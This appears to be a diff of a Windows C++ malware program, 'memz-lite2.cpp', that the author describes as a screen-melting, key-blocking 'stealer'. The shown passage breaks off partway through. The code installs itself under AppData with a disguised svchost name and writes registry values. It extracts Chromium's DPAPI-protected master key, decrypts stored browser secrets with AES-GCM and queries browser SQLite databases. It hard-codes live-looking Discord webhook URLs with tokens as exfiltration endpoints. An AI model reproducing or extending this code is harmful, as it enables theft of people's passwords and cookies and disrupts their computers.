@@ -1,13 +1,12 @@
-// ============================================================
-//  memz-lite2.cpp
-// ============================================================
-#define WINVER 0x0A00
-#define _WIN32_WINNT 0x0A00
-#define NTDDI_VERSION 0x0A000000
+// memz-lite2.cpp — live desktop melt (no window, never stops) + key blocking + volume/audio + stealer
+// cl /O2 /MT /EHsc memz-lite2.cpp /link winhttp.lib bcrypt.lib crypt32.lib shell32.lib advapi32.lib gdi32.lib user32.lib mfplat.lib mfplay.lib mfuuid.lib ole32.lib uuid.lib winmm.lib /SUBSYSTEM:WINDOWS
+
 #define WIN32_LEAN_AND_MEAN
+#define _WIN32_WINNT 0x0A00
+#define WINVER 0x0A00
+#define NTDDI_VERSION 0x0A000000
 #define UNICODE
 #define _UNICODE
-
 #include <windows.h>
 #include <winhttp.h>
 #include <bcrypt.h>
@@ -20,1085 +19,1118 @@
 #include <mfidl.h>
 #include <mmdeviceapi.h>
 #include <endpointvolume.h>
+#include <mmsystem.h>
+#include <cstdint>
+#include <cstdio>
+#include <cstdlib>
+#include <cstring>
+#include <cwchar>
+#include <ctime>
 #include <string>
 #include <vector>
+#include <set>
+#include <regex>
 #include <functional>
+#include <atomic>
 #include <thread>
-#include <cstdio>
-#include <cstdint>
 
-#pragma comment(lib, "shell32.lib")
-#pragma comment(lib, "advapi32.lib")
-#pragma comment(lib, "winmm.lib")
-#pragma comment(lib, "gdi32.lib")
-#pragma comment(lib, "user32.lib")
-#pragma comment(lib, "ole32.lib")
 #pragma comment(lib, "winhttp.lib")
 #pragma comment(lib, "bcrypt.lib")
 #pragma comment(lib, "crypt32.lib")
+#pragma comment(lib, "shell32.lib")
+#pragma comment(lib, "advapi32.lib")
+#pragma comment(lib, "gdi32.lib")
+#pragma comment(lib, "user32.lib")
 #pragma comment(lib, "mfplat.lib")
 #pragma comment(lib, "mfplay.lib")
 #pragma comment(lib, "mfuuid.lib")
+#pragma comment(lib, "ole32.lib")
 #pragma comment(lib, "uuid.lib")
+#pragma comment(lib, "winmm.lib")
 
 #ifndef MFP_OPTION_NOSCREENSAVER
 #define MFP_OPTION_NOSCREENSAVER ((MFP_CREATION_OPTIONS)2)
 #endif
 
-// ------------------------------------------------------------------ config
-static const wchar_t* kWebhook =
-    L"https://discord.com/api/webhooks/1581382470438228131/ob9gaYnOj9ohTeAgqxh9H0K5FihAJJwpWGz02SdsZ2cweYpcG5xhGH2CGX_HM5HFkq5e";
-static const wchar_t* kSoundUrl =
-    L"https://raw.githubusercontent.com/nathancheung14-prog/memz-lite2.cpp/main/05815a75-ab34-49a8-b4f6-b27e4dae82c9.mp3";
-static const wchar_t* kSoundUrlAlt =
-    L"https://cdn.jsdelivr.net/gh/nathancheung14-prog/memz-lite2.cpp@main/05815a75-ab34-49a8-b4f6-b27e4dae82c9.mp3";
+// =============================== CONFIG =================================
+static const wchar_t* WEBHOOK =
+    L"https://discord.com/api/webhooks/1582825392530526289/7r9MheRamfIgZN6wCqP1m5obssAx98XtdMqpaX6X0lffiZ0Eiif_lacmKNxxZL9-sS0d";
 
-// ------------------------------------------------------------------ GUIDs
-static const GUID kClsidMMDeviceEnumerator =
+// eerste die werkt wordt gebruikt
+static const wchar_t* SOUND_URLS[] = {
+    L"https://raw.githubusercontent.com/nathancheung14-prog/memz-lite2.cpp/main/05815a75-ab34-49a8-b4f6-b27e4dae82c9.mp3",
+    L"https://cdn.jsdelivr.net/gh/nathancheung14-prog/memz-lite2.cpp@main/05815a75-ab34-49a8-b4f6-b27e4dae82c9.mp3",
+    L"https://files.catbox.moe/3uum28.mp3",
+};
+
+static const CLSID kClsidMMDeviceEnumerator =
     { 0xBCDE0395, 0xE52F, 0x467C, { 0x8E, 0x3D, 0xC4, 0x57, 0x92, 0x91, 0x69, 0x2E } };
-static const GUID kIidIMMDeviceEnumerator =
+static const IID kIidIMMDeviceEnumerator =
     { 0xA95664D2, 0x9614, 0x4F35, { 0xA7, 0x46, 0xDE, 0x8D, 0xB6, 0x36, 0x17, 0xE6 } };
-static const GUID kIidIAudioEndpointVolume =
+static const IID kIidIAudioEndpointVolume =
     { 0x5CDF2C82, 0x841E, 0x4546, { 0x97, 0x22, 0x0C, 0xF7, 0x40, 0x78, 0x22, 0x9A } };
+// ========================================================================
 
-// ------------------------------------------------------------------ globals
-static volatile LONG g_stealDone = 0;
-static std::vector<std::pair<std::string, std::string>> g_zip;
-static std::string g_posted;
-
-// ============================================================
-//  basics
-// ============================================================
 static std::string Narrow(const std::wstring& w)
 {
-    if (w.empty()) return "";
+    if (w.empty()) return {};
     int n = WideCharToMultiByte(CP_UTF8, 0, w.c_str(), (int)w.size(), nullptr, 0, nullptr, nullptr);
     std::string s(n, 0);
     WideCharToMultiByte(CP_UTF8, 0, w.c_str(), (int)w.size(), &s[0], n, nullptr, nullptr);
     return s;
 }
-
 static std::wstring Widen(const std::string& s)
 {
-    if (s.empty()) return L"";
+    if (s.empty()) return {};
     int n = MultiByteToWideChar(CP_UTF8, 0, s.c_str(), (int)s.size(), nullptr, 0);
     std::wstring w(n, 0);
     MultiByteToWideChar(CP_UTF8, 0, s.c_str(), (int)s.size(), &w[0], n);
     return w;
 }
-
-static std::wstring TempDir()
+static std::string OemToUtf8(const std::string& s)
 {
-    wchar_t b[MAX_PATH]{};
-    GetTempPathW(MAX_PATH, b);
-    std::wstring s = b;
-    while (!s.empty() && s.back() == L'\\') s.pop_back();
-    return s;
+    int n = MultiByteToWideChar(CP_OEMCP, 0, s.c_str(), (int)s.size(), nullptr, 0);
+    std::wstring w(n, 0);
+    MultiByteToWideChar(CP_OEMCP, 0, s.c_str(), (int)s.size(), &w[0], n);
+    return Narrow(w);
 }
-
-static std::wstring LogPath() { return TempDir() + L"\\ml_log.txt"; }
-
-static void Log(const std::wstring& m)
+static bool ReadAll(const std::wstring& p, std::string& out)
 {
-    FILE* f = nullptr;
-    if (_wfopen_s(&f, LogPath().c_str(), L"a, ccs=UTF-8") == 0 && f) {
-        fwprintf(f, L"%s\r\n", m.c_str());
-        fclose(f);
-    }
-}
-
-static std::wstring SelfPath()
-{
-    wchar_t b[MAX_PATH]{};
-    GetModuleFileNameW(nullptr, b, MAX_PATH);
-    return b;
-}
-
-static std::wstring AppData() { return EnvOr(L"APPDATA", L""); }
-static std::wstring LocalAppData() { return EnvOr(L"LOCALAPPDATA", L""); }
-
-static std::wstring EnvOr(const wchar_t* name, const wchar_t* def)
-{
-    wchar_t b[1024]{};
-    DWORD n = GetEnvironmentVariableW(name, b, 1024);
-    if (n == 0 || n >= 1024) return def;
-    return b;
-}
-
-static std::wstring InstallDir() { return AppData() + L"\\MemzLite"; }
-static std::wstring InstallExe() { return InstallDir() + L"\\svchost.exe"; }
-
-static bool HasArg(const wchar_t* a)
-{
-    std::wstring c = GetCommandLineW();
-    return c.find(a) != std::wstring::npos;
-}
-
-static bool IsAdmin()
-{
-    BOOL ok = FALSE;
-    PSID sid = nullptr;
-    SID_IDENTIFIER_AUTHORITY nt = SECURITY_NT_AUTHORITY;
-    if (AllocateAndInitializeSid(&nt, 2, SECURITY_BUILTIN_DOMAIN_RID,
-        DOMAIN_ALIAS_RID_ADMINS, 0, 0, 0, 0, 0, 0, &sid)) {
-        CheckTokenMembership(nullptr, sid, &ok);
-        FreeSid(sid);
-    }
-    return ok != FALSE;
-}
-
-static std::string RunCapture(const std::wstring& cmdline)
-{
-    SECURITY_ATTRIBUTES sa{ sizeof(sa), nullptr, TRUE };
-    HANDLE r = nullptr, w = nullptr;
-    if (!CreatePipe(&r, &w, &sa, 0)) return "";
-    SetHandleInformation(r, HANDLE_FLAG_INHERIT, 0);
-
-    STARTUPINFOW si{ sizeof(si) };
-    si.dwFlags = STARTF_USESTDHANDLES;
-    si.hStdOutput = w;
-    si.hStdError = w;
-    PROCESS_INFORMATION pi{};
-
-    std::wstring c = cmdline;
-    if (!CreateProcessW(nullptr, &c[0], nullptr, nullptr, TRUE, CREATE_NO_WINDOW,
-                        nullptr, nullptr, &si, &pi)) {
-        CloseHandle(r); CloseHandle(w);
-        return "";
-    }
-    CloseHandle(w);
-
-    std::string out;
-    char buf[4096];
-    DWORD got = 0;
-    while (ReadFile(r, buf, sizeof(buf), &got, nullptr) && got)
-        out.append(buf, got);
-
-    WaitForSingleObject(pi.hProcess, 20000);
-    CloseHandle(pi.hProcess);
-    CloseHandle(pi.hThread);
-    CloseHandle(r);
-    return out;
-}
-
-static std::string ReadWholeFile(const std::wstring& p)
-{
-    std::string s;
-    FILE* f = nullptr;
-    if (_wfopen_s(&f, p.c_str(), L"rb") != 0 || !f) return s;
-    char buf[8192];
-    size_t n;
-    while ((n = fread(buf, 1, sizeof(buf), f)) > 0) s.append(buf, n);
-    fclose(f);
-    return s;
-}
-
-// ============================================================
-//  HTTP
-// ============================================================
-static bool HttpRequest(const std::wstring& url, const std::wstring& method,
-                        const std::wstring& ctype, const std::string& body,
-                        std::string* out, const std::wstring& outFile)
-{
-    URL_COMPONENTS uc{ sizeof(uc) };
-    uc.dwHostNameLength = (DWORD)-1;
-    uc.dwUrlPathLength = (DWORD)-1;
-    uc.dwExtraInfoLength = (DWORD)-1;
-    uc.dwSchemeLength = (DWORD)-1;
-    if (!WinHttpCrackUrl(url.c_str(), (DWORD)url.size(), 0, &uc)) return false;
-
-    bool https = (uc.nScheme == INTERNET_SCHEME_HTTPS);
-    std::wstring host(uc.lpszHostName, uc.dwHostNameLength);
-    std::wstring path(uc.lpszUrlPath, uc.dwUrlPathLength);
-    if (uc.dwExtraInfoLength) path.append(uc.lpszExtraInfo, uc.dwExtraInfoLength);
-
-    HINTERNET ses = WinHttpOpen(L"Mozilla/5.0", WINHTTP_ACCESS_TYPE_DEFAULT_PROXY,
-                                WINHTTP_NO_PROXY_NAME, WINHTTP_NO_PROXY_BYPASS, 0);
-    if (!ses) return false;
-
-    DWORD redir = WINHTTP_OPTION_REDIRECT_POLICY_ALWAYS;
-    WinHttpSetOption(ses, WINHTTP_OPTION_REDIRECT_POLICY, &redir, sizeof(redir));
-
-    bool ok = false;
-    HINTERNET con = WinHttpConnect(ses, host.c_str(), uc.nPort, 0);
-    if (con) {
-        HINTERNET req = WinHttpOpenRequest(con, method.c_str(), path.c_str(), nullptr,
-                                           WINHTTP_NO_REFERER, WINHTTP_DEFAULT_ACCEPT_TYPES,
-                                           https ? WINHTTP_FLAG_SECURE : 0);
-        if (req) {
-            std::wstring hdr;
-            if (!ctype.empty()) hdr = L"Content-Type: " + ctype + L"\r\n";
-
-            BOOL sent = WinHttpSendRequest(req,
-                hdr.empty() ? WINHTTP_NO_ADDITIONAL_HEADERS : hdr.c_str(),
-                hdr.empty() ? 0 : (DWORD)-1L,
-                body.empty() ? WINHTTP_NO_REQUEST_DATA : (LPVOID)body.data(),
-                (DWORD)body.size(), (DWORD)body.size(), 0);
-
-            if (sent && WinHttpReceiveResponse(req, nullptr)) {
-                DWORD code = 0, len = sizeof(code);
-                WinHttpQueryHeaders(req, WINHTTP_QUERY_STATUS_CODE | WINHTTP_QUERY_FLAG_NUMBER,
-                                    WINHTTP_HEADER_NAME_BY_INDEX, &code, &len, WINHTTP_NO_HEADER_INDEX);
-                ok = (code >= 200 && code < 300);
-                Log(L"http " + std::to_wstring(code) + L" " + url.substr(0, 90));
-
-                FILE* f = nullptr;
-                if (!outFile.empty() && ok) _wfopen_s(&f, outFile.c_str(), L"wb");
-
-                char buf[8192];
-                DWORD got = 0;
-                while (WinHttpReadData(req, buf, sizeof(buf), &got) && got) {
-                    if (f) fwrite(buf, 1, got, f);
-                    else if (out) out->append(buf, got);
-                }
-                if (f) fclose(f);
-            }
-            WinHttpCloseHandle(req);
-        }
-        WinHttpCloseHandle(con);
-    }
-    WinHttpCloseHandle(ses);
+    HANDLE h = CreateFileW(p.c_str(), GENERIC_READ, FILE_SHARE_READ | FILE_SHARE_WRITE,
+                           nullptr, OPEN_EXISTING, 0, nullptr);
+    if (h == INVALID_HANDLE_VALUE) return false;
+    DWORD sz = GetFileSize(h, nullptr), got = 0;
+    out.resize(sz);
+    bool ok = sz == 0 || (ReadFile(h, &out[0], sz, &got, nullptr) && got == sz);
+    CloseHandle(h);
     return ok;
 }
-
-static bool HttpFetch(const std::wstring& url, const std::wstring& method,
-                      const std::wstring& ctype, const std::string& body, std::string& out)
+static void WriteAll(const std::wstring& p, const std::string& d)
 {
-    return HttpRequest(url, method, ctype, body, &out, L"");
+    HANDLE h = CreateFileW(p.c_str(), GENERIC_WRITE, 0, nullptr, CREATE_ALWAYS, 0, nullptr);
+    if (h == INVALID_HANDLE_VALUE) return;
+    DWORD w; if (!d.empty()) WriteFile(h, d.data(), (DWORD)d.size(), &w, nullptr);
+    CloseHandle(h);
 }
-
-static bool HttpDownload(const std::wstring& url, const std::wstring& file)
+static std::string RunCmd(const std::string& cmd)
 {
-    DeleteFileW(file.c_str());
-    return HttpRequest(url, L"GET", L"", "", nullptr, file) &&
-           GetFileSize(CreateFileW(file.c_str(), GENERIC_READ, FILE_SHARE_READ, nullptr,
-                                   OPEN_EXISTING, 0, nullptr), nullptr) > 0;
-}
-
-// ============================================================
-//  crypto helpers
-// ============================================================
-static const char* kB64 = "ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/";
-
-static std::vector<BYTE> B64Decode(const std::string& in)
-{
-    std::vector<BYTE> out;
-    int val = 0, bits = -8;
-    for (unsigned char c : in) {
-        if (c == '=') break;
-        const char* p = strchr(kB64, c);
-        if (!p) continue;
-        val = (val << 6) + (int)(p - kB64);
-        bits += 6;
-        if (bits >= 0) { out.push_back((BYTE)((val >> bits) & 0xFF)); bits -= 8; }
-    }
+    std::string out; FILE* f = _popen(cmd.c_str(), "rb");
+    if (!f) return out;
+    char b[4096]; size_t n;
+    while ((n = fread(b, 1, sizeof b, f)) > 0) out.append(b, n);
+    _pclose(f);
     return out;
 }
+static std::wstring Env(const wchar_t* v) { wchar_t b[MAX_PATH]{}; GetEnvironmentVariableW(v, b, MAX_PATH); return b; }
+static std::wstring TempDir() { wchar_t b[MAX_PATH]{}; GetTempPathW(MAX_PATH, b); return b; }
+static std::wstring SelfPath() { wchar_t b[MAX_PATH]; GetModuleFileNameW(nullptr, b, MAX_PATH); return b; }
+static std::wstring AppData() { wchar_t b[MAX_PATH]{}; SHGetFolderPathW(nullptr, CSIDL_APPDATA, nullptr, 0, b); return b; }
+static std::wstring LocalAppData() { wchar_t b[MAX_PATH]{}; SHGetFolderPathW(nullptr, CSIDL_LOCAL_APPDATA, nullptr, 0, b); return b; }
+static std::wstring InstallDir() { return AppData() + L"\\Microsoft\\Windows\\Lite"; }
+static std::wstring InstallExe() { return InstallDir() + L"\\svchost32.exe"; }
 
-static std::string JsonStr(const std::string& j, const std::string& key)
+static void Log(const std::string& s)
 {
-    std::string k = "\"" + key + "\":\"";
+    std::wstring p = TempDir() + L"ml_log.txt";
+    HANDLE h = CreateFileW(p.c_str(), FILE_APPEND_DATA, FILE_SHARE_READ, nullptr,
+                           OPEN_ALWAYS, 0, nullptr);
+    if (h == INVALID_HANDLE_VALUE) return;
+    SetFilePointer(h, 0, nullptr, FILE_END);
+    std::string line = s + "\r\n";
+    DWORD w; WriteFile(h, line.data(), (DWORD)line.size(), &w, nullptr);
+    CloseHandle(h);
+}
+
+static bool HasArg(const wchar_t* n)
+{
+    int c; LPWSTR* a = CommandLineToArgvW(GetCommandLineW(), &c); bool f = false;
+    for (int i = 0; i < c; ++i) if (!wcscmp(a[i], n)) f = true;
+    LocalFree(a); return f;
+}
+static bool IsAdmin()
+{
+    BOOL a = FALSE; HANDLE t = nullptr;
+    if (OpenProcessToken(GetCurrentProcess(), TOKEN_QUERY, &t)) {
+        TOKEN_ELEVATION e{}; DWORD s = sizeof(e);
+        if (GetTokenInformation(t, TokenElevation, &e, s, &s)) a = e.TokenIsElevated;
+        CloseHandle(t);
+    }
+    return a != FALSE;
+}
+static void RegSetStr(HKEY r, const wchar_t* s, const wchar_t* n, const wchar_t* v)
+{
+    HKEY k; if (RegCreateKeyExW(r, s, 0, nullptr, 0, KEY_SET_VALUE, nullptr, &k, nullptr) == ERROR_SUCCESS) {
+        RegSetValueExW(k, n, 0, REG_SZ, (const BYTE*)v, (DWORD)((wcslen(v) + 1) * 2)); RegCloseKey(k);
+    }
+}
+static void RegSetDword(HKEY r, const wchar_t* s, const wchar_t* n, DWORD v)
+{
+    HKEY k; if (RegCreateKeyExW(r, s, 0, nullptr, 0, KEY_SET_VALUE, nullptr, &k, nullptr) == ERROR_SUCCESS) {
+        RegSetValueExW(k, n, 0, REG_DWORD, (const BYTE*)&v, 4); RegCloseKey(k);
+    }
+}
+static void RegDel(HKEY r, const wchar_t* s, const wchar_t* n)
+{
+    HKEY k; if (RegOpenKeyExW(r, s, 0, KEY_SET_VALUE, &k) == ERROR_SUCCESS) { RegDeleteValueW(k, n); RegCloseKey(k); }
+}
+
+// =============================== HTTP ===================================
+static int HttpFetch(const std::wstring& url, const wchar_t* method,
+                     const std::wstring& extraHeaders, const std::string& body, std::string& out)
+{
+    URL_COMPONENTS uc{ sizeof(uc) };
+    wchar_t host[256]{}, path[2048]{};
+    uc.lpszHostName = host; uc.dwHostNameLength = 256;
+    uc.lpszUrlPath = path; uc.dwUrlPathLength = 2048;
+    if (!WinHttpCrackUrl(url.c_str(), 0, 0, &uc)) return 0;
+
+    HINTERNET s = WinHttpOpen(L"Mozilla/5.0", WINHTTP_ACCESS_TYPE_DEFAULT_PROXY,
+                              WINHTTP_NO_PROXY_NAME, WINHTTP_NO_PROXY_BYPASS, 0);
+    if (!s) return 0;
+    DWORD pol = WINHTTP_OPTION_REDIRECT_POLICY_ALWAYS;
+    WinHttpSetOption(s, WINHTTP_OPTION_REDIRECT_POLICY, &pol, sizeof(pol));
+
+    HINTERNET c = WinHttpConnect(s, host, uc.nPort, 0);
+    if (!c) { WinHttpCloseHandle(s); return 0; }
+    DWORD flags = uc.nScheme == INTERNET_SCHEME_HTTPS ? WINHTTP_FLAG_SECURE : 0;
+    HINTERNET r = WinHttpOpenRequest(c, method, path, nullptr, WINHTTP_NO_REFERER,
+                                     WINHTTP_DEFAULT_ACCEPT_TYPES, flags);
+    int code = 0;
+    if (r) {
+        std::wstring h = extraHeaders;
+        WinHttpSendRequest(r, h.empty() ? WINHTTP_NO_ADDITIONAL_HEADERS : h.c_str(),
+                           h.empty() ? 0 : (DWORD)-1L,
+                           body.empty() ? nullptr : (void*)body.data(),
+                           (DWORD)body.size(), (DWORD)body.size(), 0);
+        if (WinHttpReceiveResponse(r, nullptr)) {
+            DWORD sz = sizeof(code);
+            WinHttpQueryHeaders(r, WINHTTP_QUERY_STATUS_CODE | WINHTTP_QUERY_FLAG_NUMBER,
+                                WINHTTP_HEADER_NAME_BY_INDEX, &code, &sz, WINHTTP_NO_HEADER_INDEX);
+            DWORD avail = 0;
+            do {
+                avail = 0;
+                if (!WinHttpQueryDataAvailable(r, &avail) || !avail) break;
+                std::string buf(avail, 0);
+                DWORD got = 0;
+                if (!WinHttpReadData(r, &buf[0], avail, &got)) break;
+                out.append(buf.data(), got);
+            } while (avail > 0);
+        }
+        WinHttpCloseHandle(r);
+    }
+    WinHttpCloseHandle(c); WinHttpCloseHandle(s);
+    return code;
+}
+static bool HttpOk(int code) { return code >= 200 && code < 300; }
+static std::string JsonEsc(const std::string& s)
+{
+    std::string o;
+    for (char c : s) {
+        switch (c) {
+        case '"': o += "\\\""; break;
+        case '\\': o += "\\\\"; break;
+        case '\n': o += "\\n"; break;
+        case '\r': break;
+        case '\t': o += "\\t"; break;
+        default: if ((unsigned char)c >= 32) o += c;
+        }
+    }
+    return o;
+}
+static std::string JsonStr(const std::string& j, const char* key)
+{
+    std::string k = std::string("\"") + key + "\":\"";
     size_t p = j.find(k);
-    if (p == std::string::npos) return "";
+    if (p == std::string::npos) return {};
     p += k.size();
     size_t e = j.find('"', p);
-    if (e == std::string::npos) return "";
+    if (e == std::string::npos) return {};
     return j.substr(p, e - p);
 }
 
-static std::string DpapiDecrypt(const BYTE* data, DWORD len)
+// =============================== CRYPTO =================================
+static std::vector<BYTE> B64Decode(const std::string& in)
 {
-    DATA_BLOB in{ len, (BYTE*)data }, out{};
-    std::string r;
-    if (CryptUnprotectData(&in, nullptr, nullptr, nullptr, nullptr, 0, &out)) {
-        r.assign((char*)out.pbData, out.cbData);
-        LocalFree(out.pbData);
-    }
-    return r;
+    std::vector<BYTE> out;
+    DWORD n = 0;
+    if (!CryptStringToBinaryA(in.c_str(), (DWORD)in.size(), CRYPT_STRING_BASE64, nullptr, &n, nullptr, nullptr))
+        return out;
+    out.resize(n);
+    CryptStringToBinaryA(in.c_str(), (DWORD)in.size(), CRYPT_STRING_BASE64, out.data(), &n, nullptr, nullptr);
+    out.resize(n);
+    return out;
 }
-
-static std::string GcmDecrypt(const std::vector<BYTE>& blob, const std::vector<BYTE>& key)
+static std::vector<BYTE> Dpapi(const std::vector<BYTE>& in)
 {
-    if (blob.size() < 31 || key.size() != 32) return "";
-
+    std::vector<BYTE> out;
+    if (in.empty()) return out;
+    DATA_BLOB i{ (DWORD)in.size(), (BYTE*)in.data() }, o{};
+    if (CryptUnprotectData(&i, nullptr, nullptr, nullptr, nullptr, 0, &o)) {
+        out.assign(o.pbData, o.pbData + o.cbData);
+        LocalFree(o.pbData);
+    }
+    return out;
+}
+static std::string AesGcmDecrypt(const std::vector<BYTE>& key, const BYTE* nonce, DWORD nlen,
+                                 const BYTE* ct, DWORD clen, const BYTE* tag, DWORD tlen)
+{
+    std::string out;
     BCRYPT_ALG_HANDLE alg = nullptr;
-    if (BCryptOpenAlgorithmProvider(&alg, BCRYPT_AES_ALGORITHM, nullptr, 0) != 0) return "";
+    if (BCryptOpenAlgorithmProvider(&alg, BCRYPT_AES_ALGORITHM, nullptr, 0) != 0) return out;
     BCryptSetProperty(alg, BCRYPT_CHAINING_MODE, (PUCHAR)BCRYPT_CHAIN_MODE_GCM,
                       sizeof(BCRYPT_CHAIN_MODE_GCM), 0);
-
-    BCRYPT_KEY_HANDLE hk = nullptr;
-    std::string r;
-    if (BCryptGenerateSymmetricKey(alg, &hk, nullptr, 0, (PUCHAR)key.data(), (ULONG)key.size(), 0) == 0) {
-        std::vector<BYTE> ct(blob.begin() + 15, blob.end() - 16);
-        std::vector<BYTE> tag(blob.end() - 16, blob.end());
-        std::vector<BYTE> plain(ct.size() + 16);
-
-        BCRYPT_AUTHENTICATED_CIPHER_MODE_INFO ai;
-        BCRYPT_INIT_AUTH_MODE_INFO(ai);
+    BCRYPT_KEY_HANDLE k = nullptr;
+    if (BCryptGenerateSymmetricKey(alg, &k, nullptr, 0, (PUCHAR)key.data(), (ULONG)key.size(), 0) == 0) {
+        BCRYPT_AUTHENTICATED_CIPHER_MODE_INFO ai{};
+        ai.cbSize = sizeof(ai);
         ai.dwInfoVersion = 1;
-        ai.pbNonce = (PUCHAR)&blob[3];
-        ai.cbNonce = 12;
-        ai.pbTag = tag.data();
-        ai.cbTag = 16;
-
+        ai.pbNonce = (PUCHAR)nonce; ai.cbNonce = nlen;
+        ai.pbTag = (PUCHAR)tag; ai.cbTag = tlen;
+        std::vector<BYTE> buf(clen + 16);
         ULONG done = 0;
-        if (BCryptDecrypt(hk, ct.data(), (ULONG)ct.size(), &ai, nullptr, 0,
-                          plain.data(), (ULONG)plain.size(), &done, 0) == 0)
-            r.assign((char*)plain.data(), done);
-
-        BCryptDestroyKey(hk);
+        if (BCryptDecrypt(k, (PUCHAR)ct, clen, &ai, nullptr, 0, buf.data(), (ULONG)buf.size(), &done, 0) == 0)
+            out.assign((char*)buf.data(), done);
+        BCryptDestroyKey(k);
     }
     BCryptCloseAlgorithmProvider(alg, 0);
-    return r;
+    return out;
+}
+static std::string ChromiumDecrypt(const std::string& blob, const std::vector<BYTE>& key)
+{
+    if (blob.size() < 4) return {};
+    std::string ver = blob.substr(0, 3);
+    std::vector<BYTE> raw(blob.begin(), blob.end());
+    if ((ver == "v10" || ver == "v11") && key.size() == 32 && raw.size() > 3 + 12 + 16)
+        return AesGcmDecrypt(key, raw.data() + 3, 12, raw.data() + 15, (DWORD)(raw.size() - 15 - 16),
+                             raw.data() + raw.size() - 16, 16);
+    size_t skip = raw.size() > 3 ? 3 : 0;
+    std::vector<BYTE> enc(raw.begin() + skip, raw.end());
+    std::vector<BYTE> plain = Dpapi(enc);
+    return std::string(plain.begin(), plain.end());
+}
+static std::vector<BYTE> ChromiumKey(const std::wstring& userData)
+{
+    std::string ls;
+    if (!ReadAll(userData + L"\\Local State", ls)) return {};
+    size_t p = ls.find("\"encrypted_key\":\"");
+    if (p == std::string::npos) return {};
+    p += 17;
+    size_t e = ls.find('"', p);
+    if (e == std::string::npos) return {};
+    std::vector<BYTE> raw = B64Decode(ls.substr(p, e - p));
+    if (raw.size() < 6) return {};
+    return Dpapi(std::vector<BYTE>(raw.begin() + 5, raw.end()));
 }
 
-static std::string DecryptValue(const std::vector<BYTE>& blob, const std::vector<BYTE>& key)
-{
-    if (blob.size() > 15 && blob[0] == 'v' && blob[1] == '1' &&
-        (blob[2] == '0' || blob[2] == '1')) {
-        if (key.size() == 32) return GcmDecrypt(blob, key);
-        return DpapiDecrypt(blob.data() + 3, (DWORD)blob.size() - 3);
-    }
-    if (blob.size() > 5 && memcmp(blob.data(), "DPAPI", 5) == 0)
-        return DpapiDecrypt(blob.data() + 5, (DWORD)blob.size() - 5);
-    return DpapiDecrypt(blob.data(), (DWORD)blob.size());
-}
-
-static std::vector<BYTE> ChromiumKey(const std::wstring& base)
-{
-    std::string st = ReadWholeFile(base + L"\\Local State");
-    std::string enc = JsonStr(st, "encrypted_key");
-    if (enc.empty()) return {};
-    std::vector<BYTE> raw = B64Decode(enc);
-    if (raw.size() > 5) {
-        std::string k = DpapiDecrypt(raw.data() + 5, (DWORD)raw.size() - 5);
-        return std::vector<BYTE>(k.begin(), k.end());
-    }
-    return {};
-}
-
-// ============================================================
-//  sqlite (dynamisch)
-// ============================================================
-struct sqlite3;
-struct sqlite3_stmt;
-
-typedef int (__cdecl* F_OPEN)(const char*, sqlite3**);
-typedef int (__cdecl* F_PREP)(sqlite3*, const char*, int, sqlite3_stmt**, const char**);
-typedef int (__cdecl* F_STEP)(sqlite3_stmt*);
-typedef const unsigned char* (__cdecl* F_TEXT)(sqlite3_stmt*, int);
-typedef const void* (__cdecl* F_BLOB)(sqlite3_stmt*, int);
-typedef int (__cdecl* F_BYTES)(sqlite3_stmt*, int);
-typedef int (__cdecl* F_FINAL)(sqlite3_stmt*);
-typedef int (__cdecl* F_CLOSE)(sqlite3*);
-
-struct Db
-{
-    HMODULE h = nullptr;
-    F_OPEN open = nullptr;
-    F_PREP prep = nullptr;
-    F_STEP step = nullptr;
-    F_TEXT text = nullptr;
-    F_BLOB blob = nullptr;
-    F_BYTES bytes = nullptr;
-    F_FINAL fin = nullptr;
-    F_CLOSE close = nullptr;
-    sqlite3* db = nullptr;
+// =============================== SQLITE =================================
+typedef struct sqlite3 sqlite3;
+typedef struct sqlite3_stmt sqlite3_stmt;
+struct Db {
+    HMODULE dll = nullptr;
+    int (*open)(const char*, sqlite3**, int, const char*) = nullptr;
+    int (*prepare)(sqlite3*, const char*, int, sqlite3_stmt**, const char**) = nullptr;
+    int (*step)(sqlite3_stmt*) = nullptr;
+    const unsigned char* (*text)(sqlite3_stmt*, int) = nullptr;
+    const void* (*blob)(sqlite3_stmt*, int) = nullptr;
+    int (*bytes)(sqlite3_stmt*, int) = nullptr;
+    long long (*i64)(sqlite3_stmt*, int) = nullptr;
+    int (*finalize)(sqlite3_stmt*) = nullptr;
+    int (*close)(sqlite3*) = nullptr;
 
     bool Init()
     {
-        wchar_t sys[MAX_PATH]{};
-        GetSystemDirectoryW(sys, MAX_PATH);
-        h = LoadLibraryW((std::wstring(sys) + L"\\winsqlite3.dll").c_str());
-        if (!h) return false;
-        open  = (F_OPEN)GetProcAddress(h, "sqlite3_open");
-        prep  = (F_PREP)GetProcAddress(h, "sqlite3_prepare_v2");
-        step  = (F_STEP)GetProcAddress(h, "sqlite3_step");
-        text  = (F_TEXT)GetProcAddress(h, "sqlite3_column_text");
-        blob  = (F_BLOB)GetProcAddress(h, "sqlite3_column_blob");
-        bytes = (F_BYTES)GetProcAddress(h, "sqlite3_column_bytes");
-        fin   = (F_FINAL)GetProcAddress(h, "sqlite3_finalize");
-        close = (F_CLOSE)GetProcAddress(h, "sqlite3_close");
-        return open && prep && step && text && fin && close;
+        dll = LoadLibraryW(L"winsqlite3.dll");
+        if (!dll) return false;
+        open = (decltype(open))GetProcAddress(dll, "sqlite3_open_v2");
+        prepare = (decltype(prepare))GetProcAddress(dll, "sqlite3_prepare_v2");
+        step = (decltype(step))GetProcAddress(dll, "sqlite3_step");
+        text = (decltype(text))GetProcAddress(dll, "sqlite3_column_text");
+        blob = (decltype(blob))GetProcAddress(dll, "sqlite3_column_blob");
+        bytes = (decltype(bytes))GetProcAddress(dll, "sqlite3_column_bytes");
+        i64 = (decltype(i64))GetProcAddress(dll, "sqlite3_column_int64");
+        finalize = (decltype(finalize))GetProcAddress(dll, "sqlite3_finalize");
+        close = (decltype(close))GetProcAddress(dll, "sqlite3_close");
+        return open && prepare && step && text && finalize && close;
     }
-
-    bool Run(const std::wstring& src, const char* sql,
-             const std::function<void(sqlite3_stmt*)>& row)
+    bool Query(const std::wstring& path, const char* sql, const std::function<void(sqlite3_stmt*)>& cb)
     {
-        std::wstring tmp = TempDir() + L"\\db_" + std::to_wstring(GetTickCount64()) + L".tmp";
-        if (!CopyFileW(src.c_str(), tmp.c_str(), FALSE)) return false;
-
-        std::string p = Narrow(tmp);
